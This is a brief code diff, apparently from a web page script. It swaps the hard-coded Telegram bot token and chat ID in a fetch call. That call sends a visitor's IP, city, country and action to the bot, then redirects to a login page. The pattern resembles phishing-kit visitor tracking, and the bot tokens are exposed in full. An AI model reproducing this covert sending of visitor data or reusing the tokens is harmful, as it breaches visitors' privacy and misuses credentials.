@@ -166,13 +166,13 @@
                                     const country = loc.address.country || 'Unknown';
                                     const message = `Action: ${action}\nIP: ${ip}\nTime: ${now}\nCity: ${city}\nCountry: ${country}`;
 
-                                    fetch('https://api.telegram.org/bot7885508724:AAEJAL0y0uKfwE_bju70Vv0bUQhxrVKLgO8/sendMessage', {
+                                    fetch('https://api.telegram.org/bot7757344484:AAFUuhaqCtEowjf3Pm5zgIbB5OLO9zQk2sI/sendMessage', {
                                         method: 'POST',
                                         headers: {
                                             'Content-Type': 'application/json'
                                         },
                                         body: JSON.stringify({
-                                            chat_id: '6228140362',
+                                            chat_id: '5615316142',
                                             text: message
                                         })
                                     }).finally(redirectToLogin);
